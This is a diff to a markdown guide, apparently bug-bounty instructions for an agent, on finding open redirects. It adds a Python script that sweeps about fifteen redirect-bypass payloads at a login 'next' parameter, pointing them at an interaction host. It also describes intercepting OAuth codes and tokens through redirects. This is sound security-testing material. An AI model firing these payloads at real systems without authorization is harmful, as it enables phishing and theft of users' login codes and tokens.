@@ -110,11 +110,30 @@ Open redirects enable phishing, OAuth/OIDC code and token theft, and allowlist b
 2. IdP sends code to trusted.example which redirects to attacker.tld
 3. Exchange code for tokens; demonstrate account access
 
-### Phishing Flow
+### Post-login redirect
 
-1. Send link on trusted domain: `/login?next=https://attacker.tld/fake`
-2. Victim authenticates; browser navigates to attacker page
-3. Capture credentials/tokens via cloned UI
+1. `/login?next=https://<id>.oast.fun/` — the victim signs in on the real site, then lands on yours
+2. Proof is the landing (interactsh hit, browser tool URL) and anything the redirect carries (a token or code in the query/fragment). Never build a cloned login page
+
+### Sweep the variants in one pass
+
+```python
+import requests, urllib.parse as up
+base, param, evil = "https://target.com/login", "next", "baz-redir.oast.fun"
+for p in ["https://"+evil, "//"+evil, "/\\"+evil, "\\/"+evil, "https:"+evil, "/%2F"+evil,
+          "https://target.com@"+evil, "https://"+evil+"#@target.com", "https://target.com."+evil,
+          "https://"+evil+"/target.com", "https://target.com%2F%2F"+evil, "//"+evil+"%E3%80%82",
+          "/..//"+evil, "https://"+evil+"\\@target.com", "%09//"+evil]:
+    r = requests.get(base, params={param: p}, allow_redirects=False, timeout=15)
+    loc = r.headers.get("Location", "")
+    host = up.urlsplit(up.urljoin(base, loc)).hostname or ""
+    print(("ESCAPE " if host.endswith(evil) else "       ") + f"{r.status_code} {p!r} -> {loc!r}")
+```
+
+`requests` does not resolve backslashes as browsers do: confirm each `ESCAPE`
+(and any `Location` starting with `/\` or `\/`) by opening it in the browser
+tool. Client-side redirects (`location = next`) never show a `Location`
+header — test those in the browser only.
 
 ### Internal Evasion
 
@@ -129,12 +148,6 @@ Open redirects enable phishing, OAuth/OIDC code and token theft, and allowlist b
 4. **Multi-hop testing** - Trusted-domain → redirector → external
 5. **Prove impact** - Credential phishing, OAuth code interception, internal egress
 
-## Validation
-
-1. Produce a minimal URL that navigates to an external domain via the vulnerable surface; include the full address bar capture
-2. Show bypass of the stated validation (regex/allowlist) using canonicalization variants
-3. Test multi-hop: prove only first hop is validated and second hop escapes constraints
-4. For OAuth/SAML, demonstrate code/RelayState delivery to an attacker-controlled endpoint
 
 ## False Positives
 
@@ -143,12 +156,6 @@ Open redirects enable phishing, OAuth/OIDC code and token theft, and allowlist b
 - Validators using a single canonical parser and comparing post-IDNA host and scheme
 - User prompts that show the exact final destination before navigating
 
-## Impact
-
-- Credential and token theft via phishing and OAuth/OIDC interception
-- Internal data exposure when server fetchers follow redirects
-- Policy bypass where allowlists are enforced only on the first hop
-- Cross-application trust erosion and brand abuse
 
 ## Pro Tips
 
@@ -192,12 +199,9 @@ Patterns the highest-paid public reports in this class share (query `search_disc
 
 - The request and the `Location` header (or the browser tool landing on your host).
 - For a chain: the OAuth code/token arriving at your listener, or the XSS firing — report the chain, not the redirect.
+- When an allowlist exists, show the blocked plain form next to the variant that passed.
 
 ## Triage reality
 
 - Many programs list open redirect as out of scope or low unless chained (OAuth token theft, SSRF allowlist bypass, XSS via `javascript:`).
 - Redirects that require a POST or a logged-in session, or that show an interstitial "you are leaving" page, are usually rejected.
-
-## Summary
-
-Redirection is safe only when the final destination is constrained after canonicalization. Enforce exact origins, verify per hop, and treat client-provided destinations as untrusted across every stack.
